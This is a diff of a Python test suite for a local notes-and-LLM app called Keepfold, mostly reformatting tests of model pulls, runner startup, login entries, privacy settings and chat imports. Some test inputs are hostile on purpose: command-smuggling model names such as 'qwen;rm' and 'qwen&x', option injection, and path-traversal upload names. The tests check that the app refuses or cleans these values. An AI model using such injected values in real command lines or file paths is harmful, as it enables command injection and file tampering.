     downloads, dest, asked = tmp_path / "dl", tmp_path / "chosen" / "mine.png", []
     downloads.mkdir()
     dest.parent.mkdir()
     monkeypatch.setenv("KEEPFOLD_DOWNLOADS_DIR", str(downloads))
-    monkeypatch.setitem(__import__("sys").modules, "webview",
-                        SimpleNamespace(FileDialog=SimpleNamespace(SAVE=30)))
+    monkeypatch.setitem(
+        __import__("sys").modules, "webview", SimpleNamespace(FileDialog=SimpleNamespace(SAVE=30))
+    )
 
     def dialog(kind, **kw):
         asked.append((kind, kw["directory"], kw["save_filename"]))
         return [str(dest)] if len(asked) == 1 else None
+
     app.desktop = SimpleNamespace(win=SimpleNamespace(create_file_dialog=dialog))
     assert call(app, "POST", "/api/brain/picture", body)[:2] == (200, {"saved": "mine.png"})
     assert dest.read_bytes() == png
@@ -1068,9 +1252,14 @@ def test_llm_page_lists_both_runners_chat_models_and_the_recommendation(app, mon
     """Ollama and LM Studio models, embedding models left out by the chat's rule, and the
     model Setup would recommend for this computer."""
     monkeypatch.setattr(status, "ollama_models", lambda: ["nomic-embed-text:latest", "qwen3.5:4b"])
-    monkeypatch.setattr(status, "lms_models", lambda: [
-        {"key": "qwen/qwen3.5-2b", "name": "Qwen", "size": None, "params": ""},
-        {"key": "text-embedding-bge-small", "name": "BGE", "size": None, "params": ""}])
+    monkeypatch.setattr(
+        status,
+        "lms_models",
+        lambda: [
+            {"key": "qwen/qwen3.5-2b", "name": "Qwen", "size": None, "params": ""},
+            {"key": "text-embedding-bge-small", "name": "BGE", "size": None, "params": ""},
+        ],
+    )
     monkeypatch.setattr(wizard, "hardware", lambda: {"kind": "gpu", "gb": 8.0, "label": "8 GB"})
     _, llm, _, _ = call(app, "GET", "/api/llm")
     assert llm["ollama"] == ["qwen3.5:4b"]
@@ -1086,17 +1275,26 @@ def test_llm_settings_store_the_runner(app):
         c = taint.config()["localllm"]
         return c.get("model"), c.get("runner")
 
-    assert call(app, "POST", "/api/llm/settings", {"model": "qwen3.5:4b",
-                                                   "runner": "ollama"})[0] == 200
+    assert (
+        call(app, "POST", "/api/llm/settings", {"model": "qwen3.5:4b", "runner": "ollama"})[0]
+        == 200
+    )
     assert saved() == ("qwen3.5:4b", "ollama")
-    assert call(app, "POST", "/api/llm/settings", {"model": "qwen/qwen3.5-2b",
-                                                   "runner": "lmstudio"})[0] == 200
+    assert (
+        call(app, "POST", "/api/llm/settings", {"model": "qwen/qwen3.5-2b", "runner": "lmstudio"})[
+            0
+        ]
+        == 200
+    )
     assert saved() == ("qwen/qwen3.5-2b", "lmstudio")
     call(app, "POST", "/api/llm/settings", {"model": "qwen3.5:4b", "runner": "ollama"})
     assert call(app, "POST", "/api/llm/settings", {"model": "gemma3:2b"})[0] == 200
     assert saved() == ("gemma3:2b", "lmstudio")  # no runner: an LM Studio choice, as before
-    for bad in ({"model": "gemma3:2b", "runner": "openai"}, {"model": "x", "runner": None},
-                {"model": "bad name", "runner": "ollama"}):
+    for bad in (
+        {"model": "gemma3:2b", "runner": "openai"},
+        {"model": "x", "runner": None},
+        {"model": "bad name", "runner": "ollama"},
+    ):
         assert call(app, "POST", "/api/llm/settings", bad)[0] == 400, bad
     assert saved() == ("gemma3:2b", "lmstudio")
     assert call(app, "POST", "/api/llm/settings", {"background_model": "qwen3.5:9b"})[0] == 200
@@ -1107,18 +1305,47 @@ def test_llm_settings_store_the_runner(app):
     assert "background_model" not in taint.config()["localllm"]
 
 
-@pytest.mark.parametrize("name", ["qwen3.5:4b", "gemma3:2b", "library/qwen3:8b",
-                                  "someone/my-model:q4_k_m", "llama3.2", "qwen3.5:4b-q4_K_M",
-                                  "a" * 100])
+@pytest.mark.parametrize(
+    "name",
+    [
+        "qwen3.5:4b",
+        "gemma3:2b",
+        "library/qwen3:8b",
+        "someone/my-model:q4_k_m",
+        "llama3.2",
+        "qwen3.5:4b-q4_K_M",
+        "a" * 100,
+    ],
+)
 def test_pull_name_accepted(name):
     assert wizard.ollama_name(name) == name
 
 
-@pytest.mark.parametrize("name", [
-    "qwen3.5 4b", " qwen3.5:4b", "qwen3.5:4b\n", "https://ollama.com/library/qwen3",
-    "ollama.com/qwen3", "a/b/c", "-flag", "--insecure", "Qwen3.5:4b", "qwen3:-Q4",
-    "qwen;rm", "qwen&x", 'q"x', "a" * 101, "", None, 5, "gpt-oss:120b-cloud",
-    "deepseek-v3.1:671b-cloud", "qwen3:cloud"])
+@pytest.mark.parametrize(
+    "name",
+    [
+        "qwen3.5 4b",
+        " qwen3.5:4b",
+        "qwen3.5:4b\n",
+        "https://ollama.com/library/qwen3",
+        "ollama.com/qwen3",
+        "a/b/c",
+        "-flag",
+        "--insecure",
+        "Qwen3.5:4b",
+        "qwen3:-Q4",
+        "qwen;rm",
+        "qwen&x",
+        'q"x',
+        "a" * 101,
+        "",
+        None,
+        5,
+        "gpt-oss:120b-cloud",
+        "deepseek-v3.1:671b-cloud",
+        "qwen3:cloud",
+    ],
+)
 def test_pull_name_refused(name):
     with pytest.raises(ValueError):
         wizard.ollama_name(name)
@@ -1126,16 +1353,18 @@ def test_pull_name_refused(name):
 
 def test_llm_pull_runs_ollama_pull_with_the_name(app, monkeypatch):
     started = []
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (
-        started.append(args), FakeProc(b"pulling 50%\rsuccess\n"))[1])
+    monkeypatch.setattr(
+        actions,
+        "_popen",
+        lambda args, **k: (started.append(args), FakeProc(b"pulling 50%\rsuccess\n"))[1],
+    )
     monkeypatch.setattr(wizard, "ollama_size", lambda name: 10**9)  # never ollama.com
     monkeypatch.setattr(wizard, "free_space_ok", lambda p, n: (True, ""))
     assert call(app, "POST", "/api/llm/pull", {"name": "-x"})[0] == 400
     assert call(app, "POST", "/api/llm/pull", {"name": "gpt-oss:20b-cloud"})[0] == 400
     call(app, "POST", "/api/llm/pull", {"name": "gemma3:2b"})  # not installed
     assert "not installed" in wait_job(app)["error"] and started == []
-    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama"
-                        else None)
+    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama" else None)
     call(app, "POST", "/api/llm/pull", {"name": "gemma3:2b"})  # installed, not answering
     assert wizard.STOPPED.format("Ollama") in wait_job(app)["error"] and started == []
     monkeypatch.setattr(status, "ollama_models", lambda: [])
@@ -1162,8 +1391,11 @@ def test_recommendation_by_memory(monkeypatch):
     monkeypatch.setattr(targets, "_which", lambda c: "nvidia-smi")
     monkeypatch.setattr(targets, "_run", lambda a, timeout=0: (True, "8192\n6144\n"))
     wizard.hardware.cache_clear()  # probed once per app run
-    assert wizard.hardware() == {"kind": "gpu", "gb": 8.0,
-                                 "label": "8 GB of graphics memory (NVIDIA)"}
+    assert wizard.hardware() == {
+        "kind": "gpu",
+        "gb": 8.0,
+        "label": "8 GB of graphics memory (NVIDIA)",
+    }
     monkeypatch.setattr(targets, "_which", lambda c: None)
     assert wizard.hardware()["kind"] == "gpu"  # cached
     # no Apple Silicon or AMD card either: a Mac runner's unified memory counts as graphics memory
@@ -1195,10 +1427,15 @@ class FakeProc:
 
 def test_setup_pull_streams_progress_and_cancels(app, monkeypatch):
     started = []
-    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama"
-                        else None)
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (
-        started.append(args), FakeProc(b"pulling 10%\rpulling 100%\r\nsuccess\n"))[1])
+    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama" else None)
+    monkeypatch.setattr(
+        actions,
+        "_popen",
+        lambda args, **k: (
+            started.append(args),
+            FakeProc(b"pulling 10%\rpulling 100%\r\nsuccess\n"),
+        )[1],
+    )
     call(app, "POST", "/api/setup/pull", {"model": "2b", "runner": "ollama"})  # not serving
     assert wizard.STOPPED.format("Ollama") in wait_job(app)["error"] and started == []
     monkeypatch.setattr(status, "ollama_models", lambda: [])
@@ -1226,8 +1463,9 @@ def test_setup_install_runs_only_the_shown_command(app, monkeypatch):
         assert "yourself" in wait_job(app)["error"]
         return
     started = []
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (started.append(args),
-                                                              FakeProc(b"ok\n"))[1])
+    monkeypatch.setattr(
+        actions, "_popen", lambda args, **k: (started.append(args), FakeProc(b"ok\n"))[1]
+    )
     call(app, "POST", "/api/setup/install", {})
     wait_job(app)
     assert started == [plan["run"]]
@@ -1250,8 +1488,11 @@ def test_setup_test_turns_the_model_on(app, monkeypatch):
     job = wait_job(app)
     assert job["error"] is None and job["result"]["answer"] == "programming"
     assert seen[0]["localllm"]["enabled"] is True
-    assert taint.config()["localllm"] == {"enabled": True, "model": "qwen3.5:4b",
-                                          "runner": "ollama"}
+    assert taint.config()["localllm"] == {
+        "enabled": True,
+        "model": "qwen3.5:4b",
+        "runner": "ollama",
+    }
 
 
 def test_runner_states_and_a_stopped_test_says_start(app, monkeypatch):
@@ -1259,8 +1500,7 @@ def test_runner_states_and_a_stopped_test_says_start(app, monkeypatch):
 
     assert wizard.runner_state("ollama") == "not_installed"
     assert wizard.runner_state("lmstudio") == "not_installed"
-    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama"
-                        else None)
+    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama" else None)
     assert wizard.runner_state("ollama") == "stopped"
     _, s, _, _ = call(app, "GET", "/api/setup")
     assert s["runner"]["ollama"]["state"] == "stopped" and not s["runner"]["done"]
@@ -1279,11 +1519,11 @@ def test_start_ollama_detached_then_waits_until_it_answers(monkeypatch, home):
     import sys
 
     started, serving = [], []
-    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama"
-                        else None)
+    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama" else None)
     monkeypatch.setattr(status, "ollama_models", lambda: [] if serving else None)
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (
-        started.append((args, k)), serving.append(1)))
+    monkeypatch.setattr(
+        actions, "_popen", lambda args, **k: (started.append((args, k)), serving.append(1))
+    )
     out = wizard.start("ollama")
     assert out["ok"] and out["state"] == "running"
     args, k = started[0]
@@ -1309,10 +1549,16 @@ def test_start_lmstudio_runs_lms_server_start(monkeypatch, fakes):
 
     ports = [None]
     monkeypatch.setattr(status, "lms_path", lambda: "C:\\lms\\lms.exe")
-    monkeypatch.setattr(localllm, "lmstudio_state", lambda config=None: {
-        "port": ports[-1], "loaded": []})
-    monkeypatch.setattr(targets, "_run", lambda args, timeout=300: (
-        fakes.append(list(args)), ports.append(1234), (True, "started"))[-1])
+    monkeypatch.setattr(
+        localllm, "lmstudio_state", lambda config=None: {"port": ports[-1], "loaded": []}
+    )
+    monkeypatch.setattr(
+        targets,
+        "_run",
+        lambda args, timeout=300: (fakes.append(list(args)), ports.append(1234), (True, "started"))[
+            -1
+        ],
+    )
     assert wizard.runner_state("lmstudio") == "stopped"
     out = wizard.start("lmstudio")
     assert out["ok"] and fakes[-1] == ["C:\\lms\\lms.exe", "server", "start"]
@@ -1324,14 +1570,27 @@ def test_start_lmstudio_runs_lms_server_start(monkeypatch, fakes):
         wizard.start("llamacpp")
 
 
-@pytest.mark.parametrize("plat,systemd,rel,on_cmds", [
-    ("darwin", False, "Library/LaunchAgents/keepfold-browse-receiver.plist",
-     [["launchctl", "load", "-w"]]),
-    ("linux", True, ".config/systemd/user/keepfold-browse-receiver.service",
-     [["systemctl", "--user", "daemon-reload"],
-      ["systemctl", "--user", "enable", "keepfold-browse-receiver.service"]]),
-    ("linux", False, ".config/autostart/keepfold-browse-receiver.desktop", []),
-])
+@pytest.mark.parametrize(
+    "plat,systemd,rel,on_cmds",
+    [
+        (
+            "darwin",
+            False,
+            "Library/LaunchAgents/keepfold-browse-receiver.plist",
+            [["launchctl", "load", "-w"]],
+        ),
+        (
+            "linux",
+            True,
+            ".config/systemd/user/keepfold-browse-receiver.service",
+            [
+                ["systemctl", "--user", "daemon-reload"],
+                ["systemctl", "--user", "enable", "keepfold-browse-receiver.service"],
+            ],
+        ),
+        ("linux", False, ".config/autostart/keepfold-browse-receiver.desktop", []),
+    ],
+)
 def test_start_at_login_outside_windows(monkeypatch, home, fakes, plat, systemd, rel, on_cmds):
     """G6: a LaunchAgent, a systemd user unit, or an XDG autostart entry; shown first, written
     only by the click, and removed again."""
@@ -1342,8 +1601,9 @@ def test_start_at_login_outside_windows(monkeypatch, home, fakes, plat, systemd,
     monkeypatch.setattr(sys, "platform", plat)
     monkeypatch.setattr(status, "_systemd", lambda: systemd)
     monkeypatch.delenv("XDG_CONFIG_HOME", raising=False)
-    monkeypatch.setattr(targets, "_run", lambda args, timeout=300: (
-        fakes.append(list(args)), (True, ""))[-1])
+    monkeypatch.setattr(
+        targets, "_run", lambda args, timeout=300: (fakes.append(list(args)), (True, ""))[-1]
+    )
     root, f = PurePosixPath("/home/sam/my vault 100%"), home / rel
     assert status.login_task() == {"supported": True, "exists": False}
     shown = status.login_shown(root)
@@ -1366,8 +1626,13 @@ def test_start_at_login_outside_windows(monkeypatch, home, fakes, plat, systemd,
     fakes.clear()
     actions.login(type("Job", (), {"say": lambda self, s: None})(), root, False)
     assert not f.exists() and status.login_task()["exists"] is False
-    assert [c[:3] for c in fakes] == ([["launchctl", "unload", "-w"]] if plat == "darwin" else
-                                      [["systemctl", "--user", "disable"]] if systemd else [])
+    assert [c[:3] for c in fakes] == (
+        [["launchctl", "unload", "-w"]]
+        if plat == "darwin"
+        else [["systemctl", "--user", "disable"]]
+        if systemd
+        else []
+    )
 
 
 def test_setup_vault_creates_and_points(app, tmp_path, home):
@@ -1377,18 +1642,21 @@ def test_setup_vault_creates_and_points(app, tmp_path, home):
     assert job["error"] is None and (target / ".keepfold").is_dir()
     assert app.root == target.resolve()
     from keepfold import taint
+
     assert Path(taint.config()["vault"]) == target.resolve()
     code, out, _, _ = call(app, "POST", "/api/setup/vault", {"path": "relative/path"})
     assert code == 400 and "full path" in out["error"]  # refused before any job starts
 
 
-def test_setup_vault_refuses_a_temp_folder_before_making_anything(app, vault, tmp_path, home,
-                                                                  monkeypatch):
+def test_setup_vault_refuses_a_temp_folder_before_making_anything(
+    app, vault, tmp_path, home, monkeypatch
+):
     """FX1 1: with a real vault in use, a temp folder is refused before `keepfold init` makes
     anything there; a first setup (no vault yet) may still use one (Status warns later)."""
     import tempfile
 
     from keepfold import cli, taint
+
     systemp = tmp_path / "systemp"
     systemp.mkdir()
     monkeypatch.setattr(tempfile, "gettempdir", lambda: str(systemp))
@@ -1399,13 +1667,15 @@ def test_setup_vault_refuses_a_temp_folder_before_making_anything(app, vault, tm
     assert not (systemp / "demo").exists() and app.root == vault
     assert Path(taint.config()["vault"]) == vault
     taint.write_config({"vault": None})  # a new user: their only choice is not blocked
-    out = wizard.make_vault(type("Job", (), {"say": lambda self, s: None})(),
-                            str(systemp / "first"))[1]
+    out = wizard.make_vault(
+        type("Job", (), {"say": lambda self, s: None})(), str(systemp / "first")
+    )[1]
     assert out["ok"] and (systemp / "first" / ".keepfold").is_dir()
 
 
 def test_change_folder_leaves_another_installs_start_at_login_alone(
-        app, vault, tmp_path, monkeypatch, _no_real_run_key):
+    app, vault, tmp_path, monkeypatch, _no_real_run_key
+):
     """A login entry this Keepfold did not make for the old folder (another install's receiver,
     or another vault) is never re-pointed by a vault move: a test copy once took over the
     owner's real entry this way."""
@@ -1425,7 +1695,8 @@ def test_change_folder_leaves_another_installs_start_at_login_alone(
 
 
 def test_change_folder_asks_to_move_connected_apps_and_moves_start_at_login(
-        app, vault, tmp_path, home, monkeypatch, _no_real_run_key):
+    app, vault, tmp_path, home, monkeypatch, _no_real_run_key
+):
     """FX1 6b/6c: after a real vault change the job says `reconnect` while an app still
     names the old folder (Connect's Apply moves it); Start at login is re-registered for the
     new vault (registration mocked). The same folder again changes nothing."""
@@ -1458,8 +1729,9 @@ def test_setup_state_and_no_download_without_a_click(app, monkeypatch):
     assert all(m["size"] and m["tradeoff"] for m in s["model"]["options"])
     assert s["model"]["recommend"] == "2b"
     started = []
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (started.append(args),
-                                                              FakeProc(b"done\n"))[1])
+    monkeypatch.setattr(
+        actions, "_popen", lambda args, **k: (started.append(args), FakeProc(b"done\n"))[1]
+    )
     call(app, "POST", "/api/setup/embed", {})
     wait_job(app)
     assert started[0][1:3] == ["model", "download"]
@@ -1472,20 +1744,28 @@ def test_setup_state_and_no_download_without_a_click(app, monkeypatch):
 def _private_on(home, on=True):
     (home / ".keepfold").mkdir(exist_ok=True)
     (home / ".keepfold" / "config.yaml").write_text(
-        f"vault: x\nbrowse:\n  private_mcp: {'true' if on else 'false'}\n", encoding="utf-8")
+        f"vault: x\nbrowse:\n  private_mcp: {'true' if on else 'false'}\n", encoding="utf-8"
+    )
 
 
 def _home_bytes(home) -> bytes:
-    return b"".join(p.read_bytes() for p in home.rglob("*") if p.is_file()
-                    and ".keepfold" not in p.parts)
+    return b"".join(
+        p.read_bytes() for p in home.rglob("*") if p.is_file() and ".keepfold" not in p.parts
+    )
 
 
 def test_no_target_writes_private_but_lm_studio_opt_in(home):
     for t in targets.targets():  # every app found on this (temp) computer
         for p in t.paths():
             p.parent.mkdir(parents=True, exist_ok=True)
-    for d in (".claude", ".gemini", ".codex", "APPDATA/Claude",  # Claude Desktop on Windows,
-              "Library/Application Support/Claude", ".config/Claude"):  # macOS, Linux
+    for d in (
+        ".claude",
+        ".gemini",
+        ".codex",
+        "APPDATA/Claude",  # Claude Desktop on Windows,
+        "Library/Application Support/Claude",
+        ".config/Claude",
+    ):  # macOS, Linux
         (home / d).mkdir(parents=True, exist_ok=True)
     ids = [t.id for t in targets.targets()]
     assert all(targets.by_id()[i].detect() for i in ids)
@@ -1507,8 +1787,11 @@ def test_no_target_writes_private_but_lm_studio_opt_in(home):
     lms = home / ".lmstudio" / "mcp.json"
     assert json.loads(lms.read_text())["mcpServers"]["keepfold"]["args"][-1] == "--private"
     assert targets.by_id()["lmstudio"].private()
-    rest = [p for p in home.rglob("*") if p.is_file() and p != lms and ".keepfold" not in p.parts
-            and not p.name.endswith(".bak")]
+    rest = [
+        p
+        for p in home.rglob("*")
+        if p.is_file() and p != lms and ".keepfold" not in p.parts and not p.name.endswith(".bak")
+    ]
     assert not [p for p in rest if b"--private" in p.read_bytes()]
     targets.apply_all({"lmstudio": True}, ENTRY)  # unticking the opt-in takes it out
     assert "--private" not in lms.read_text() and not targets.by_id()["lmstudio"].private()
@@ -1533,6 +1816,7 @@ def test_connect_offers_private_only_for_lm_studio_when_on(app, home):
 def test_browsing_privacy_defaults_and_categories(app, home):
     from keepfold import taint
     from keepfold.browse import lists
+
     s = call(app, "GET", "/api/browse")[1]["settings"]
     assert s["visible_to_claude"] is False and s["private_mcp"] is False  # a new user
     assert s["hidden_from_claude"] == s["categories"] == list(lists.CATEGORIES)
@@ -1540,25 +1824,38 @@ def test_browsing_privacy_defaults_and_categories(app, home):
 
     (home / ".keepfold").mkdir(exist_ok=True)
     (home / ".keepfold" / "config.yaml").write_text(
-        "vault: V\nrerank: false\nbrowse:\n  browsers: [chrome]\n", encoding="utf-8")
-    body = {"visible_to_claude": True, "private_mcp": True, "deny": [], "allow": [],
-            "private": [], "hidden_from_claude": ["health", "adult"],
-            "skip_categories": ["adult", "betting"]}
+        "vault: V\nrerank: false\nbrowse:\n  browsers: [chrome]\n", encoding="utf-8"
+    )
+    body = {
+        "visible_to_claude": True,
+        "private_mcp": True,
+        "deny": [],
+        "allow": [],
+        "private": [],
+        "hidden_from_claude": ["health", "adult"],
+        "skip_categories": ["adult", "betting"],
+    }
     assert call(app, "POST", "/api/browse/settings", body)[0] == 200
     c = taint.config()
     assert c["vault"] == "V" and c["rerank"] is False and c["browse"]["browsers"] == ["chrome"]
     b = c["browse"]
     assert "hidden_from_claude" not in b and b["private_mcp"] is True  # C9: the allowlist
-    assert b["cloud_categories"] == [x for x in lists.CATEGORIES
-                                     if x not in ("adult", "health")]
+    assert b["cloud_categories"] == [x for x in lists.CATEGORIES if x not in ("adult", "health")]
     assert b["skip_categories"] == ["adult", "betting"]
     assert (b["adult"], b["sensitive"]) == ("skip", "private")  # legacy pair kept in step
     s = call(app, "GET", "/api/browse")[1]["settings"]
-    assert s["visible_to_claude"] and s["private_mcp"] and s["skip_categories"] == [
-        "adult", "betting"] and s["hidden_from_claude"] == ["adult", "health"]
+    assert (
+        s["visible_to_claude"]
+        and s["private_mcp"]
+        and s["skip_categories"] == ["adult", "betting"]
+        and s["hidden_from_claude"] == ["adult", "health"]
+    )
 
-    for bad in ({"skip_categories": ["cats"]}, {"hidden_from_claude": "health"},
-                {"private_mcp": "yes"}):
+    for bad in (
+        {"skip_categories": ["cats"]},
+        {"hidden_from_claude": "health"},
+        {"private_mcp": "yes"},
+    ):
         assert call(app, "POST", "/api/browse/settings", {**body, **bad})[0] == 400
     assert call(app, "POST", "/api/browse/settings", {**body, "private_mcp": False})[0] == 200
     assert taint.config()["browse"]["private_mcp"] is False
@@ -1567,18 +1864,36 @@ def test_browsing_privacy_defaults_and_categories(app, home):
 # ---- onboarding: runner start, one-click model, guided imports -----------------------------
 
 EXPORTS = Path(__file__).parent / "fixtures" / "exports"
-NEW_POSTS = ("/api/import/upload", "/api/import/preview", "/api/import/run", "/api/setup/start",
-             "/api/setup/model", "/api/update/check", "/api/update/apply")
+NEW_POSTS = (
+    "/api/import/upload",
+    "/api/import/preview",
+    "/api/import/run",
+    "/api/setup/start",
+    "/api/setup/model",
+    "/api/update/check",
+    "/api/update/apply",
+)
 
 
-def upload(app, data: bytes, name: str, *, length: int | None = None,
-           ctype="application/octet-stream", token=True) -> tuple[int, dict | None]:
+def upload(
+    app,
+    data: bytes,
+    name: str,
+    *,
+    length: int | None = None,
+    ctype="application/octet-stream",
+    token=True,
+) -> tuple[int, dict | None]:
     """A raw upload; `length` may claim more than is sent (the body is then not sent)."""
     with socket.create_connection(("127.0.0.1", app.port), timeout=30) as s:
-        head = ["POST /api/import/upload HTTP/1.1", f"Host: 127.0.0.1:{app.port}",
-                f"Content-Type: {ctype}", f"X-Keepfold-Name: {name}",
-                f"Content-Length: {len(data) if length is None else length}",
-                "Connection: close"] + ([f"X-Keepfold-Token: {app.token}"] if token else [])
+        head = [
+            "POST /api/import/upload HTTP/1.1",
+            f"Host: 127.0.0.1:{app.port}",
+            f"Content-Type: {ctype}",
+            f"X-Keepfold-Name: {name}",
+            f"Content-Length: {len(data) if length is None else length}",
+            "Connection: close",
+        ] + ([f"X-Keepfold-Token: {app.token}"] if token else [])
         s.sendall(("\r\n".join(head) + "\r\n\r\n").encode() + (data if length is None else b""))
         raw = b""
         while chunk := s.recv(65536):
@@ -1612,10 +1927,14 @@ def test_upload_keeps_localized_activity_names_and_nothing_hostile(app, home):
     """Takeout's localized My Activity names stay ones activity_file knows; a path, a dot or a
     device name can never reach the file name (the upload-<hex>- prefix comes first)."""
     from keepfold.browse import takeout
-    names = {"MeineAktivitäten.json": "MeineAktivitäten.json",
-             "マイアクティビティ.json": "マイアクティビティ.json",
-             "मेरी गतिविधि.json": "मेरीगतिविधि.json",
-             "..\\..\\CON.json": "CON.json", "a:b.c/../NUL .json": "NUL.json"}
+
+    names = {
+        "MeineAktivitäten.json": "MeineAktivitäten.json",
+        "マイアクティビティ.json": "マイアクティビティ.json",
+        "मेरी गतिविधि.json": "मेरीगतिविधि.json",
+        "..\\..\\CON.json": "CON.json",
+        "a:b.c/../NUL .json": "NUL.json",
+    }
     for raw, kept in names.items():
         code, body = upload(app, b"[]", quote(raw))
         assert code == 200, raw
@@ -1642,11 +1961,13 @@ def test_port_reuse_only_where_it_skips_time_wait():
 def test_tidy_about_me_starts_no_index_build(app, monkeypatch):
     """Tidy reads me/ pages only, so its Keepfold builds no Index (one each pass otherwise)."""
     from keepfold.mcp_server import Keepfold
+
     builds = []
 
     def no_build(self):
         builds.append(1)
         raise AssertionError("tidy needed the index")
+
     monkeypatch.setattr(Keepfold, "_build_index", lambda self: builds.append(1))
     monkeypatch.setattr(Keepfold, "index", property(no_build))
     assert set(app.tidy_about_me()) >= {"moved", "retired"}
@@ -1655,11 +1976,14 @@ def test_tidy_about_me_starts_no_index_build(app, monkeypatch):
 
 def test_guided_chat_import_previews_then_imports(app, home):
     from keepfold import chats
+
     data = (EXPORTS / "chatgpt_conversations.json").read_bytes()
     _, up = upload(app, data, "conversations.json")
     out = chats.export_root() / "chatgpt"
-    assert call(app, "POST", "/api/import/preview", {"source": "chatgpt",
-                                                     "upload": up["upload"]})[0] == 200
+    assert (
+        call(app, "POST", "/api/import/preview", {"source": "chatgpt", "upload": up["upload"]})[0]
+        == 200
+    )
     job = wait_job(app)
     r = job["result"]
     assert job["error"] is None and r["kind"] == "import-preview" and r["already"] == 0
@@ -1672,8 +1996,12 @@ def test_guided_chat_import_previews_then_imports(app, home):
     assert len(list(out.glob("*.jsonl"))) == r["found"] and str(out) in job["result"]["lines"][0]
     assert up["upload"] not in app.uploads and not list((home / ".keepfold" / "tmp").iterdir())
     # the path field, and the card's status
-    call(app, "POST", "/api/import/preview", {"source": "chatgpt",
-                                              "path": str(EXPORTS / "chatgpt_conversations.json")})
+    call(
+        app,
+        "POST",
+        "/api/import/preview",
+        {"source": "chatgpt", "path": str(EXPORTS / "chatgpt_conversations.json")},
+    )
     assert wait_job(app)["result"]["already"] == r["found"]
     _, s, _, _ = call(app, "GET", "/api/setup")
     assert s["imports"]["chatgpt"]["count"] == r["found"] and s["imports"]["claude"]["count"] == 0
@@ -1682,16 +2010,20 @@ def test_guided_chat_import_previews_then_imports(app, home):
     _, bad = upload(app, b"not json", "x.json")
     call(app, "POST", "/api/import/preview", {"source": "claude", "upload": bad["upload"]})
     assert wait_job(app)["error"] and bad["upload"] not in app.uploads
-    for body in ({"source": "myspace", "path": str(EXPORTS)}, {"source": "chatgpt"},
-                 {"source": "chatgpt", "path": "relative/x.zip"},
-                 {"source": "chatgpt", "path": str(home / "missing.zip")},
-                 {"source": "chatgpt", "upload": "nope"}):
+    for body in (
+        {"source": "myspace", "path": str(EXPORTS)},
+        {"source": "chatgpt"},
+        {"source": "chatgpt", "path": "relative/x.zip"},
+        {"source": "chatgpt", "path": str(home / "missing.zip")},
+        {"source": "chatgpt", "upload": "nope"},
+    ):
         assert call(app, "POST", "/api/import/preview", body)[0] == 400, body
 
 
 def test_google_activity_goes_through_the_browse_import(app, home, monkeypatch):
     from keepfold import semantic
     from keepfold.browse import build, sources
+
     monkeypatch.setattr(sources, "discover", lambda *a, **k: [])
     path = str(EXPORTS / "takeout_MyActivity.json")
     seen: list[bytes] = []
@@ -1707,8 +2039,13 @@ def test_google_activity_goes_through_the_browse_import(app, home, monkeypatch):
 
     def fake_run(v, srcs, settings, *, takeout=None, **kw):
         runs.append(takeout)
-        return {"sources": 0, "takeout": len(takeout), "private_written": 2,
-                "days_from": "2026-09-28"}
+        return {
+            "sources": 0,
+            "takeout": len(takeout),
+            "private_written": 2,
+            "days_from": "2026-09-28",
+        }
+
     monkeypatch.setattr(build, "run", fake_run)
     monkeypatch.setattr(semantic, "load_embedder", lambda *a, **k: lambda texts: None)
     call(app, "POST", "/api/import/run", {"source": "google-activity", "path": path})
@@ -1721,10 +2058,14 @@ def test_google_activity_goes_through_the_browse_import(app, home, monkeypatch):
 
 def test_setup_start_and_one_click_model(app, monkeypatch):
     from keepfold import localllm, taint
+
     started = []
-    monkeypatch.setattr(wizard, "start", lambda r: (started.append(r),
-                                                     {"ok": True, "lines": ["running"]})[1],
-                        raising=False)
+    monkeypatch.setattr(
+        wizard,
+        "start",
+        lambda r: (started.append(r), {"ok": True, "lines": ["running"]})[1],
+        raising=False,
+    )
     call(app, "POST", "/api/setup/start", {"runner": "ollama"})
     assert wait_job(app)["result"]["ok"] and started == ["ollama"]
     assert call(app, "POST", "/api/setup/start", {"runner": "vllm"})[0] == 400
@@ -1735,12 +2076,13 @@ def test_setup_start_and_one_click_model(app, monkeypatch):
 
         def classify(self, text, labels):
             return "programming", 0.9
-    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama"
-                        else None)
+
+    monkeypatch.setattr(targets, "_which", lambda c: "C:\\o\\ollama.exe" if c == "ollama" else None)
     monkeypatch.setattr(status, "ollama_models", lambda: [])
     pulled = []
-    monkeypatch.setattr(actions, "_popen", lambda args, **k: (pulled.append(args),
-                                                              FakeProc(b"success\n"))[1])
+    monkeypatch.setattr(
+        actions, "_popen", lambda args, **k: (pulled.append(args), FakeProc(b"success\n"))[1]
+    )
     monkeypatch.setattr(localllm, "find", lambda config=None, **_: Fake())
     call(app, "POST", "/api/setup/model", {"model": "2b", "runner": "ollama"})
     job = wait_job(app)
@@ -1757,6 +2099,7 @@ def embed(monkeypatch):
     from conftest import FakeEmbed
 
     from keepfold import semantic
+
     monkeypatch.setattr(semantic, "_embedder", FakeEmbed())
 
 
@@ -1766,6 +2109,7 @@ def llm(monkeypatch):
     from test_chat import Stream
 
     from keepfold import cloudllm, localllm
+
     s = Stream("ollama", ["Move the pointer", " on the smaller side [1]."], delay=0.01)
     monkeypatch.setattr(localllm, "find", lambda config=None, **_: s.runner())
     monkeypatch.setattr(cloudllm, "find", lambda *a, **k: pytest.fail("cloud runner used"))
@@ -1794,20 +2138,37 @@ def test_chat_test_runs_as_a_job_on_a_click(app, monkeypatch):
     from keepfold import chat_eval
 
     asked = []
-    q = {"id": "Q01", "question": "How many?", "status": "fail", "why": ["missing '23'"],
-         "answer": "<b>22</b>"}
